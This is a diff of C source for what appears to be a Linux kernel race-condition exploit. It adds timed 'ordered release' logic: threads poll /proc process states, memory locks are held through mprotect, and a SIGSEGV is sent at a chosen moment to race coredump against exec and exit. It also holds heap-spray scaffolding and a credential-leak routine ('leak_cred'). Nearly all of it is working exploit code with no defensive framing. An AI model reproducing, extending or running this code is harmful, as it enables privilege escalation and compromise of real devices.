+     * between exit_mm and exit_notify, delaying Z past the crash's
+     * coredump_wait request.  Runs before the parent's release; the parent
+     * waits for prep_done so the lever is in place first.
+     */
+    if (g_order)
+    {
+        int n = 0, unshared = 0;
+
+        if (!g_leader_away)
+            logf("[!] exit lever: leader is not on a locker/little CPU; the "
+                 "delay will be ~3x shorter\n");
+        if (g_exit_files > 0)
+        {
+            struct rlimit rl;
+
+            if (!getrlimit(RLIMIT_NOFILE, &rl) && rl.rlim_cur < rl.rlim_max)
+            {
+                rl.rlim_cur = rl.rlim_max;
+                (void)setrlimit(RLIMIT_NOFILE, &rl);
+            }
+            if (syscall(SYS_unshare, CLONE_FILES) == 0)
+            {
+                unshared = 1;
+                for (int i = 0; i < g_exit_files; i++)
+                {
+                    if (open("/dev/null", O_RDONLY) < 0)
+                        break;
+                    n++;
+                }
+            }
+            else
+                logf("[!] exit lever: unshare(CLONE_FILES) failed: %s\n",
+                     strerror(errno));
+        }
+        if (g_stage_page)
+        {
+            atomic_store(&g_stage_page->prep_unshared, unshared);
+            atomic_store(&g_stage_page->prep_nfiles, n);
+            atomic_store(&g_stage_page->prep_done, 1);
+        }
+        if (n != g_exit_files)
+            logf("[!] exit lever: opened %d/%d descriptors\n", n,
+                 g_exit_files);
+    }
     for (;;)
         sched_yield();
 }
@@ -2047,6 +2343,138 @@ static int task_state(int pid)
 }
 
 struct kill_args { int target; int crasher; int sentinel; };
+
+struct leader_obs { int target; int crasher; };
+
+/* The ordered release's process-table observations, done by the parent (a
+ * different process: none of this is in the critical window).  'D' means the
+ * old main thread is blocked on the gate's first hold; seeing it is what lets
+ * the gate take the second hold (the safety rule is never release blind).
+ * When the leader is next seen NOT in 'D', its exit_mm read has been granted
+ * (the second hold is being handed the lock); the stamp is recorded for the
+ * timeline but does NOT release the crash -- a release there leaves the
+ * second hold as a write holder, and the crash's fault handler waits it out
+ * (validation 2026-12-10).  The gate releases the crash at the second-hold
+ * request.  A comm of "yexec" on the tgid is de_thread()'s pid exchange: the
+ * takeover has passed its last fatal-signal check.  All times go into the
+ * shared page for the run record and the checker. */
+static _Atomic int g_obs_stop;
+
+static void *leader_observer(void *x)
+{
+    struct leader_obs *o = x;
+    int T = o->target;
+    int seen_d = 0, seen_run = 0, seen_gone = 0;
+
+    while (!atomic_load(&g_obs_stop))
+    {
+        if (!seen_d)
+        {
+            int st = task_state(T);
+
+            if (st == 'D')
+            {
+                seen_d = 1;
+                if (g_stage_page)
+                {
+                    atomic_store(&g_stage_page->t_leader_d, now_ns());
+                    atomic_store(&g_stage_page->h2_go, 1);
+                }
+                /* Gate the crash on the second gate's stamp (t_h2_arm,
+                 * stored just before its mprotect): the crash's coredump
+                 * write must be behind the second hold in the wait list.  The
+                 * stamp establishes that the second gate has begun; the 1 ms
+                 * guard covers the two kernel preludes (the gate's mprotect
+                 * entry vs the kill's signal delivery + do_coredump) and any
+                 * preemption of the gate between its stamp and its syscall.
+                 * The upper bound (crash before Z) is tens of ms away, so the
+                 * guard is free on the late side.  The
+                 * signal is a core-dumping one, so do_coredump takes the
+                 * write lock directly -- no fault-handler read.  Without the
+                 * stamp, fail closed: no crash rather than one ahead of the
+                 * second hold. */
+                {
+                    unsigned long long t0 = now_ns();
+                    int stamped = 0;
+
+                    if (g_stage_page)
+                    {
+                        while (now_ns() - t0 < 200000000ull)
+                        {
+                            if (atomic_load(&g_stage_page->t_h2_arm))
+                            {
+                                stamped = 1;
+                                break;
+                            }
+                        }
+                    }
+                    if (!stamped)
+                    {
+                        if (g_stage_page)
+                            atomic_store(&g_stage_page->sched_err,
+                                         SCHED_ERR_NO_H2);
+                    }
+                    else
+                    {
+                        usleep(1000);
+                        if (o->crasher > 0)
+                        {
+                            if (g_stage_page)
+                                atomic_store(&g_stage_page->t_crash_flag,
+                                             now_ns());
+                            (void)kill(o->crasher, SIGSEGV);
+                        }
+                    }
+                }
+            }
+        }
+        else if (!seen_run)
+        {
+            int st = task_state(T);
+
+            /* First sample after 'D' that is not 'D': the read lock is
+             * released (the second hold is being handed the lock).  A 'Z'
+             * sample means the run/exit window was missed; releasing then is
+             * late for the takeover's read, but still after the read's
+             * release, so it is no worse than not releasing. */
+            if (st && st != 'D')
+            {
+                seen_run = 1;
+                if (g_stage_page)
+                    atomic_store(&g_stage_page->t_leader_run, now_ns());
+            }
+        }
+        if (!seen_gone)
+        {
+            char path[48], buf[32];
+            int fd;
+            ssize_t n;
+
+            snprintf(path, sizeof path, "/proc/%d/comm", T);
+            fd = open(path, O_RDONLY);
+            if (fd >= 0)
+            {
+                n = read(fd, buf, sizeof buf - 1);
+                close(fd);
+                if (n > 0)
+                {
+                    buf[n] = 0;
+                    if (!strncmp(buf, "yexec", 5))
+                    {
+                        seen_gone = 1;
+                        if (g_stage_page)
+                            atomic_store(&g_stage_page->t_leader_gone,
+                                         now_ns());
+                    }
+                }
+            }
+        }
+        if (seen_d && seen_run && seen_gone)
+            break;
+        usleep(200);
+    }
+    return NULL;
+}
 
 static void *kill_dump_thread(void *x)
 {
@@ -2824,6 +3252,25 @@ static void plant_env_init(void)
         if (v >= 256 && v <= 60000)
             g_vma_count = v;
     }
+    /* The ordered-release constants are internal and bounded (the plan's B and
+     * the exit-work amount); these overrides exist for the device series and
+     * the checker, not as user-facing knobs. */
+    if ((e = getenv("TIMER_EXIT_FILES")))
+    {
+        int v = atoi(e);
+
+        if (v >= 0 && v <= EXIT_FILES_MAX)
+            g_exit_files = v;
+    }
+    if ((e = getenv("TIMER_ORDER_B_US")))
+    {
+        unsigned long long v = strtoull(e, NULL, 10) * 1000ull;
+
+        if (v <= ORDER_B_MAX_NS)
+            g_order_wait_b_ns = v;
+    }
+    if ((e = getenv("TIMER_ORDER")))
+        g_order_env = atoi(e) != 0;
     if (g_stage_attempts < 1)
         g_stage_attempts = 1;
 }
@@ -2833,7 +3280,9 @@ static void plant_env_init(void)
 static void log_plant_stage(int tag, const char *when)
 {
     unsigned long long t1, t2, t3, t4, t5, cf, cx, tk, now;
+    unsigned long long th1, th2a, th2e, tld, trun, tlgo, h2h;
     long long r2, r3, r4, r5, rcf, rcx, rk, kd, kz;
+    long long rh1, rh2a, rh2e, rld, rrun, rlgo;
     int krc, kerr;
 
     if (!g_stage_page)
@@ -2846,6 +3295,13 @@ static void log_plant_stage(int tag, const char *when)
     cf = atomic_load(&g_stage_page->t_crash_flag);
     cx = atomic_load(&g_stage_page->t_crash_fault);
     tk = atomic_load(&g_stage_page->t_kill);
+    th1 = atomic_load(&g_stage_page->t_h1_end);
+    th2a = atomic_load(&g_stage_page->t_h2_arm);
+    th2e = atomic_load(&g_stage_page->t_h2_end);
+    tld = atomic_load(&g_stage_page->t_leader_d);
+    trun = atomic_load(&g_stage_page->t_leader_run);
+    tlgo = atomic_load(&g_stage_page->t_leader_gone);
+    h2h = atomic_load(&g_stage_page->h2_hold_us);
     krc = atomic_load(&g_stage_page->kill_ret);
     kerr = atomic_load(&g_stage_page->kill_errno);
     now = now_ns();
@@ -2858,6 +3314,12 @@ static void log_plant_stage(int tag, const char *when)
         rcf = (long long)(cf - t1) / 1000;
         rcx = (long long)(cx - t1) / 1000;
         rk = tk ? (long long)(tk - t1) / 1000 : -1;
+        rh1 = th1 ? (long long)(th1 - t1) / 1000 : -1;
+        rh2a = th2a ? (long long)(th2a - t1) / 1000 : -1;
+        rh2e = th2e ? (long long)(th2e - t1) / 1000 : -1;
+        rld = tld ? (long long)(tld - t1) / 1000 : -1;
+        rrun = trun ? (long long)(trun - t1) / 1000 : -1;
+        rlgo = tlgo ? (long long)(tlgo - t1) / 1000 : -1;
         if (!t2) r2 = -1;
         if (!t3) r3 = -1;
         if (!t4) r4 = -1;
@@ -2874,6 +3336,12 @@ static void log_plant_stage(int tag, const char *when)
         rcf = cf ? (long long)(cf / 1000) : -1;
         rcx = cx ? (long long)(cx / 1000) : -1;
         rk = tk ? (long long)(tk / 1000) : -1;
+        rh1 = th1 ? (long long)(th1 / 1000) : -1;
+        rh2a = th2a ? (long long)(th2a / 1000) : -1;
+        rh2e = th2e ? (long long)(th2e / 1000) : -1;
+        rld = tld ? (long long)(tld / 1000) : -1;
+        rrun = trun ? (long long)(trun / 1000) : -1;
+        rlgo = tlgo ? (long long)(tlgo / 1000) : -1;
     }
     /* kd: the killer's latency after the exec entered execve (us).
      * kz: the parent's observation time minus the kill (us): kill->zombie at
@@ -2887,15 +3355,26 @@ static void log_plant_stage(int tag, const char *when)
     }
     else if (krc >= 0)
         kerr = 0;
+    /* Ordered release (core_state, gate on): h1/h2a/h2e/h2h are the two holds
+     * (h2a is the second hold's request), d/run/gone the parent's observations
+     * of the old main thread (run is where the crash is released), serr the
+     * fail-closed code.  A zero h2e is expected on a working plant: the
+     * crash's zap kills the gate at the second hold's return. */
     logf("[stage] plant%d %s stage=%u err=%u timeout=%u hold=%lluus vmas=%u "
          "t1=%lld t2=%lld t3=%lld t4=%lld t5=%lld "
-         "cf=%lld cx=%lld kill=%lld kd=%lld kz=%lld krc=%d kerr=%d us(%s)\n",
+         "cf=%lld cx=%lld kill=%lld kd=%lld kz=%lld krc=%d kerr=%d "
+         "h1=%lld h2a=%lld h2e=%lld h2h=%llu d=%lld run=%lld gone=%lld "
+         "serr=%u ord=%d files=%d un=%d us(%s)\n",
          tag, when, atomic_load(&g_stage_page->stage),
          atomic_load(&g_stage_page->err), atomic_load(&g_stage_page->timeout),
          atomic_load(&g_stage_page->gate_hold_us),
          atomic_load(&g_stage_page->gate_vmas),
          (long long)(t1 ? 0 : -1), r2, r3, r4, r5, rcf, rcx, rk, kd, kz,
-         krc, kerr, t1 ? "rel" : "abs");
+         krc, kerr, rh1, rh2a, rh2e, h2h, rld, rrun, rlgo,
+         atomic_load(&g_stage_page->sched_err), g_order,
+         atomic_load(&g_stage_page->prep_nfiles),
+         atomic_load(&g_stage_page->prep_unshared),
+         t1 ? "rel" : "abs");
 }
 
 static void run_plant(unsigned long long target, int tag, int mode,
@@ -2905,12 +3384,20 @@ static void run_plant(unsigned long long target, int tag, int mode,
     unsigned long long pfn = 0, slab_pfn = 0;
     unsigned char *payload = NULL;
     pthread_t th[SPRAY_THREADS];
+    pthread_t obs_th;
+    struct leader_obs obs;
+    int obs_started = 0;
     struct spray_arg args[SPRAY_THREADS];
     int ready_p[2], ack_p[2], tid_p[2], timer_go[2], arm_p[2];
     long t_arm = -1, t_go = 0;
     memset(res, 0, sizeof(*res));
     memset(&g_tax, 0, sizeof(g_tax)); /* V3B: per-attempt classification */
     plant_env_init();
+    if (plan_plant_cpus() < 0)
+    {
+        logf("[-] plant%d: layout lost\n", tag);
+        return;
+    }
     logf("[+] vma range: %lu VMAs (%lu MB)\n", g_vma_count,
          (g_vma_count * PAGE) >> 20);
     logf("[+] spray schedule: %s (pre=%d post=%d) main_on_victim=%d gate=%d idle=%d leader_away=%d kill_dump=%d\n",
@@ -2933,6 +3420,14 @@ static void run_plant(unsigned long long target, int tag, int mode,
     }
     if (g_stage_page)
         memset(g_stage_page, 0, PAGE);
+    /* The ordered release needs the gate and one shared page (the gate's
+     * second-hold handshake and the parent's observations).  Without either,
+     * the old single-hold shape stays available as the diagnostic control. */
+    g_order = (TRIGGER == TRIGGER_CORE_STATE) && g_gate_env &&
+              g_stage_page != NULL && g_order_env;
+    logf("[+] ordered release: %s (B=%lluus exit_files=%d)\n",
+         g_order ? "on (two holds)" : "off (single hold / no gate)",
+         g_order_wait_b_ns / 1000ull, g_exit_files);
     pid_t T = fork();
     if (T < 0)
     {
@@ -3282,6 +3777,36 @@ static void run_plant(unsigned long long target, int tag, int mode,
         }
     }
     /*
+     * Start the two process-table observations before the release: 'D' arms
+     * the gate's second hold, the comm change records the pid exchange.
+     * Failure to start is not fatal; the gate fails closed without the arm.
+     */
+    if (g_order)
+    {
+        obs.target = (int)T;
+        obs.crasher = ids.crasher;
+        atomic_store(&g_obs_stop, 0);
+        if (!pthread_create(&obs_th, NULL, leader_observer, &obs))
+            obs_started = 1;
+        else
+            logf("[!] plant%d leader observer failed; the gate will stay at "
+                 "one hold\n", tag);
+        /* The exit-work lever must be in place before the release. */
+        {
+            unsigned long long t0 = now_ns();
+
+            while (!atomic_load(&g_stage_page->prep_done))
+            {
+                if (now_ns() - t0 > 2000000000ull)
+                {
+                    logf("[!] plant%d exit lever prep timeout\n", tag);
+                    break;
+                }
+                usleep(200);
+            }
+        }
+    }
+    /*
      * Release the race without spray CPU contention; V is already captured,
      * so the burst can start immediately after the zombie appears.
      */
@@ -3325,6 +3850,11 @@ static void run_plant(unsigned long long target, int tag, int mode,
     unlink("core"); /* a stale dump from an earlier attempt */
     if (wait_zombie(T, &si))
     {
+        if (obs_started)
+        {
+            atomic_store(&g_obs_stop, 1);
+            pthread_join(obs_th, NULL);
+        }
         atomic_store(&g_burst, 1); /* TAXONOMY BUILD: unblock the sprayers */
         atomic_store(&g_stop_spray, 1);
         atomic_store(&g_burst2, 1);
@@ -3336,6 +3866,11 @@ static void run_plant(unsigned long long target, int tag, int mode,
             pin_role(g_cpus.log, "main");
         g_held++;
         return;
+    }
+    if (obs_started)
+    {
+        atomic_store(&g_obs_stop, 1);
+        pthread_join(obs_th, NULL);
     }
     logf("[+] plant%d target=%d etid=%d zombie code=%d status=%d\n",
          tag, T, etid, si.si_code, si.si_status);
@@ -3369,7 +3904,12 @@ static void run_plant(unsigned long long target, int tag, int mode,
         {
             int st = 0;
 
-            /* execve succeeded: no stale node, safe to reap and retry. */
+            /* execve succeeded: no stale node, safe to reap and retry.  The
+             * crash was never released (the gate failed closed, or the crash
+             * lost the line); stop the crasher rather than let it spin out its
+             * wait on the old mm. */
+            if (g_order && ids.crasher > 0)
+                (void)kill(ids.crasher, SIGKILL);
             waitpid(T, &st, 0);
             logf("[-] plant%d exec succeeded (status=%d); retryable\n",
                  tag, si.si_status);
@@ -3577,6 +4117,8 @@ static unsigned long long leak_cred(unsigned char *raw,
                 logf("[wake] spin page unavailable; pipe wake\n");
         }
         trace_start();
+        if (plan_leak_cpus() < 0)
+            logf("[-] leak: layout lost\n");
         p = fork();
         if (p == 0)
         {
@@ -3597,8 +4139,11 @@ static unsigned long long leak_cred(unsigned char *raw,
             dup2(s2, 4);
             close(s2);
             {
-                int lc = pin_mask(g_plan.leak_mask, g_plan.n_leak,
-                                  "leak child");
+                int leak_list[CPU_ALLOC_MAX_CPUS];
+                int n_leak = mask_list(
+                    pinning_mask(&g_layout, pinning_find(&g_layout, "leak")),
+                    leak_list, CPU_ALLOC_MAX_CPUS);
+                int lc = pin_mask(leak_list, n_leak, "leak child");
 
                 if (lc < 0)
                 {
